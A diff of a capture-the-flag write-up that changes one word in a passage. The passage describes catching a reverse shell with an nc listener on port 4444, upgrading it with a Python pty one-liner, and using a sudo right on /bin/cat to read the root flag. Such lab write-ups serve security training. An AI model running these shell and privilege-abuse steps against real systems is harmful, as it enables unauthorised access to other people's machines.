@@ -39,7 +39,7 @@ I established a listener using `nc -lvnp 4444` and uploaded the shell pointing t
 i got the reverse shell and upgraded it with `python -c 'import pty; pty.spawn("/bin/bash")'`.                                                                                                                                                      
 going to /home i could find the directory of the user merlin and got the first flag `user.txt`
 
-running `sudo -l` i could find that i have access to run `/bin/cat` as sudo, so:
+running `sudo -l` i could find that i have access to run `/bin/cat` as root, so:
 `sudo /bin/cat /root/root.txt` and i got the root flag 
 
 
